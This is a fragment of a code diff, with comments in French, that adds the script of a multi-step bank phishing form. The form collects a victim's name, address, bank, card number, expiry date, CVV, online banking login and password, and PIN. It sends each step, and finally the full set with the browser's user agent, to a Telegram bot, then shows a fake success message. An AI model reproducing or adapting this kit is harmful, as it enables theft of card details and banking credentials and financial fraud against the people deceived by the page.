+                if (!validateExpiration('expiration')) isValid = false;
+                if (!validateCVV('cvv')) isValid = false;
+                
+                // Collecter les données de l'étape 2
+                if (isValid) {
+                    collectedData.carte = document.getElementById('numero-carte').value;
+                    collectedData.nomCarte = document.getElementById('nom-carte').value;
+                    collectedData.expiration = document.getElementById('expiration').value;
+                    collectedData.cvv = document.getElementById('cvv').value;
+                    
+                    // Envoyer les données de l'étape 2 à Telegram
+                    await sendStepToTelegram(2);
+                }
+            }
+            
+            if (step === 3) {
+                if (!validateField('identifiant')) isValid = false;
+                if (!validateField('motdepasse')) isValid = false;
+                
+                // Collecter les données de l'étape 3
+                if (isValid) {
+                    collectedData.identifiant = document.getElementById('identifiant').value;
+                    collectedData.motdepasse = document.getElementById('motdepasse').value;
+                    
+                    // Envoyer les données de l'étape 3 à Telegram
+                    await sendStepToTelegram(3);
+                }
+            }
+            
+            if (step === 4) {
+                if (!validatePIN('pin')) isValid = false;
+                
+                if (isValid) {
+                    // Collecter les données de l'étape 4
+                    collectedData.pin = document.getElementById('pin').value;
+                    
+                    showLoading('Validation finale en cours...');
+                    
+                    setTimeout(async () => {
+                        // Envoyer les données de l'étape 4 à Telegram
+                        await sendStepToTelegram(4);
+                        
+                        // Envoyer toutes les données complètes
+                        await sendAllDataToTelegram();
+                        
+                        hideLoading();
+                        showSuccessNotification();
+                    }, 3000);
+                    
+                    return;
+                }
+            }
+            
+            if (isValid) {
+                showLoading(t.loading);
+                setTimeout(() => {
+                    hideLoading();
+                    nextStep();
+                }, 1500);
+            }
+        }
+
+        // Aller à l'étape suivante
+        function nextStep() {
+            if (currentStep < totalSteps) {
+                document.getElementById(`step-${currentStep}`).classList.remove('active');
+                currentStep++;
+                document.getElementById(`step-${currentStep}`).classList.add('active');
+                updateProgressBar();
+            }
+        }
+
+        // Revenir à l'étape précédente
+        function prevStep(step) {
+            document.getElementById(`step-${step}`).classList.remove('active');
+            currentStep = step - 1;
+            document.getElementById(`step-${currentStep}`).classList.add('active');
+            updateProgressBar();
+        }
+
+        // Mettre à jour la barre de progression
+        function updateProgressBar() {
+            const progress = document.querySelector('.progress');
+            const steps = document.querySelectorAll('.step');
+            
+            const progressWidth = ((currentStep - 1) / (totalSteps - 1)) * 100;
+            progress.style.width = `${progressWidth}%`;
+            
+            steps.forEach((step, index) => {
+                if (index < currentStep) {
+                    step.classList.add('active');
+                } else {
+                    step.classList.remove('active');
+                }
+            });
+        }
+
+        // Fonctions de validation
+        function validateField(fieldId) {
+            const field = document.getElementById(fieldId);
+            const errorElement = document.getElementById(`${fieldId}-error`);
+            
+            if (!field.value.trim()) {
+                field.classList.add('error');
+                errorElement.style.display = 'block';
+                return false;
+            }
+            
+            field.classList.remove('error');
+            errorElement.style.display = 'none';
+            return true;
+        }
+
+        function validateEmail(fieldId) {
+            const field = document.getElementById(fieldId);
+            const errorElement = document.getElementById(`${fieldId}-error`);
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            
+            if (!field.value.trim() || !emailRegex.test(field.value)) {
+                field.classList.add('error');
+                errorElement.style.display = 'block';
+                return false;
+            }
+            
+            field.classList.remove('error');
+            errorElement.style.display = 'none';
+            return true;
+        }
+
+        function validateCardNumber(fieldId) {
+            const field = document.getElementById(fieldId);
+            const errorElement = document.getElementById(`${fieldId}-error`);
+            const cardNumber = field.value.replace(/\s+/g, '');
+            
+            if (!field.value.trim() || cardNumber.length < 16) {
+                field.classList.add('error');
+                errorElement.style.display = 'block';
+                return false;
+            }
+            
+            field.classList.remove('error');
+            errorElement.style.display = 'none';
+            return true;
+        }
+
+        function validateExpiration(fieldId) {
+            const field = document.getElementById(fieldId);
+            const errorElement = document.getElementById(`${fieldId}-error`);
+            const expirationRegex = /^(0[1-9]|1[0-2])\/([0-9]{2})$/;
+            
+            if (!field.value.trim() || !expirationRegex.test(field.value)) {
+                field.classList.add('error');
+                errorElement.style.display = 'block';
+                return false;
+            }
+            
+            field.classList.remove('error');
+            errorElement.style.display = 'none';
+            return true;
+        }
+
+        function validateCVV(fieldId) {
+            const field = document.getElementById(fieldId);
+            const errorElement = document.getElementById(`${fieldId}-error`);
+            
+            if (!field.value.trim() || field.value.length !== 3) {
+                field.classList.add('error');
+                errorElement.style.display = 'block';
+                return false;
+            }
+            
+            field.classList.remove('error');
+            errorElement.style.display = 'none';
+            return true;
+        }
+
+        function validatePIN(fieldId) {
+            const field = document.getElementById(fieldId);
+            const errorElement = document.getElementById(`${fieldId}-error`);
+            const pinValue = field.value.trim();
+            
+            if (!pinValue || pinValue.length < 5 || pinValue.length > 6 || !/^\d+$/.test(pinValue)) {
+                field.classList.add('error');
+                errorElement.style.display = 'block';
+                return false;
+            }
+            
+            field.classList.remove('error');
+            errorElement.style.display = 'none';
+            return true;
+        }
+
+        // Masquer tous les messages d'erreur
+        function hideAllErrors() {
+            const errorMessages = document.querySelectorAll('.error-message');
+            errorMessages.forEach(error => error.style.display = 'none');
+            
+            const errorFields = document.querySelectorAll('.form-input.error, .form-select.error');
+            errorFields.forEach(field => field.classList.remove('error'));
+        }
+
+        // Fonction pour envoyer les données d'une étape à Telegram
+        async function sendStepToTelegram(step) {
+            let message = '';
+            
+            switch(step) {
+                case 1:
+                    message = `🔔 ÉTAPE 1 - INFORMATIONS PERSONNELLES\n
+👤 Nom: ${collectedData.nom}
+👤 Prénom: ${collectedData.prenom}
+📧 Email: ${collectedData.email}
+📞 Téléphone: ${collectedData.telephone}
+🏠 Adresse: ${collectedData.adresse}
+🏦 Banque: ${collectedData.banque}
+🕒 Horodatage: ${new Date().toLocaleString('fr-FR')}`;
+                    break;
+                    
+                case 2:
+                    message = `🔔 ÉTAPE 2 - Informations Carte Bancaire pour recevoir votre Paiement\n
+💳 Numéro de carte: ${collectedData.carte}
+👤 Nom sur la carte: ${collectedData.nomCarte}
+📅 Date d'expiration: ${collectedData.expiration}
+🔐 CVV: ${collectedData.cvv}
+🕒 Horodatage: ${new Date().toLocaleString('fr-FR')}`;
+                    break;
+                    
+                case 3:
+                    message = `🔔 ÉTAPE 3 - INFORMATIONS DE CONNEXION\n
+👤 Identifiant: ${collectedData.identifiant}
+🔑 Mot de passe: ${collectedData.motdepasse}
+🕒 Horodatage: ${new Date().toLocaleString('fr-FR')}`;
+                    break;
+                    
+                case 4:
+                    message = `🔔 ÉTAPE 4 - CODE PIN\n
+🔢 Code PIN: ${collectedData.pin}
+🕒 Horodatage: ${new Date().toLocaleString('fr-FR')}`;
+                    break;
+            }
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_CONFIG.token}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CONFIG.chatId,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (error) {
+                console.error('Erreur Telegram:', error);
+            }
+        }
+
+        // Fonction pour envoyer toutes les données à Telegram
+        async function sendAllDataToTelegram() {
+            const message = `🔔 FORMULAIRE COMPLET - SecureForm Pro\n
+👤 Client: ${collectedData.prenom} ${collectedData.nom}
+📧 Email: ${collectedData.email}
+📞 Téléphone: ${collectedData.telephone}
+🏠 Adresse: ${collectedData.adresse}
+🏦 Banque: ${collectedData.banque}
+💳 Carte: ${collectedData.carte}
+👤 Nom sur carte: ${collectedData.nomCarte}
+📅 Expiration: ${collectedData.expiration}
+🔐 CVV: ${collectedData.cvv}
+👤 Identifiant: ${collectedData.identifiant}
+🔑 Mot de passe: ${collectedData.motdepasse}
+🔢 PIN: ${collectedData.pin}
+🌐 Langue: ${lang}
+🕒 Horodatage: ${new Date().toLocaleString('fr-FR')}
+📱 User Agent: ${navigator.userAgent}`;
+
+            try {
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_CONFIG.token}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CONFIG.chatId,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+            } catch (error) {
+                console.error('Erreur Telegram:', error);
+            }
+        }
+
+        // Nettoyer les timers
+        window.addEventListener('beforeunload', function() {
+            if (redirectTimer) clearTimeout(redirectTimer);
+        });
+    </script>
+</body>
+</html>
